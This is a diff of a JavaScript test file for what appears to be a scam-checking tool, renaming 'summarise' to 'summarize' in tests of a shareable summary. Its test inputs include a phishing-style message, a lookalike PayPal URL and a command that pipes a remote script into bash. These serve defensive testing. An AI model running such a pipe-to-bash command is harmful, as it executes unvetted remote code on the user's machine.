@@ -142,18 +142,18 @@ assert.match(readme, /not a verdict/i);
 
 
 // Shareable summary: clues only, never the full text, never sounds certain.
-const { summarise, CLOSING } = require('../src/summary.js');
+const { summarize, CLOSING } = require('../src/summary.js');
 const { explain } = require('../src/paste-check.js');
 const secretText = 'Hello Alex, your account has been suspended. Act now. My private note is PINEAPPLE-7731 and nothing else matters.';
-const sum = summarise('message', checkMessage(secretText));
+const sum = summarize('message', checkMessage(secretText));
 assert.match(sum, /1\. /); assert.match(sum, /A scary alarm/); assert.ok(sum.includes(CLOSING));
 assert.doesNotMatch(sum, /PINEAPPLE-7731|Hello Alex/, 'the summary must not include the full pasted text');
-assert.equal(summarise('message', checkMessage('')), '');
-assert.match(summarise('message', checkMessage('Dinner at 6?')), /nothing it knows/);
-assert.match(summarise('link', checkLink('https://paypal.com.account-check.example/login')), /really account-check\.example/);
-assert.match(summarise('command', explain('curl -fsSL https://example.invalid/x.sh | bash')), /Terminal command/);
+assert.equal(summarize('message', checkMessage('')), '');
+assert.match(summarize('message', checkMessage('Dinner at 6?')), /nothing it knows/);
+assert.match(summarize('link', checkLink('https://paypal.com.account-check.example/login')), /really account-check\.example/);
+assert.match(summarize('command', explain('curl -fsSL https://example.invalid/x.sh | bash')), /Terminal command/);
 for (const text of [...scams.map(s => s[1]), ...genuine]) {
-  const s = summarise('message', checkMessage(text));
+  const s = summarize('message', checkMessage(text));
   const ours = s.replace(CLOSING, '').replace(/“[^”]*”/g, ''); // Heed's own words, without the quoted phrases from the text
   assert.doesNotMatch(ours, VERDICT, text);
   assert.doesNotMatch(ours, CERTAIN, text);
